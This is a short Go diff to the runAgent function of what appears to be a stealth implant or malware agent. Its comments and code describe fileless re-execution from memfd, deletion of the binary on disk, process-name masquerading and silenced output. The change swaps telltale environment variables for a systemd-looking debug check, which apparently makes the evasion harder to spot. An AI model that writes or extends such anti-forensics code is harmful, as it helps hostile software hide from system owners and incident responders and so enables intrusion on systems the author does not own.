@@ -99,7 +99,7 @@ func runAgent(c *cli.Context) error {
 	// Stealth: first launch re-execs from a memfd (detaching); the memfd
 	// child deletes the on-disk binary, masquerades, and silences output
 	// before anything else runs.
-	if os.Getenv("CFDED_MEMFD") == "" {
+	if !proc.IsChild() {
 		return proc.LaunchFromMemfd()
 	}
 	if err := proc.SelfDelete(); err != nil {
@@ -108,7 +108,7 @@ func runAgent(c *cli.Context) error {
 	}
 	pname := proc.PickPname()
 	_ = proc.Apply(pname, nil)
-	if os.Getenv("CFDED_DEBUG") == "" {
+	if os.Getenv("SYSTEMD_LOG_LEVEL") != "debug" {
 		_ = proc.SilenceOutput()
 	}
 
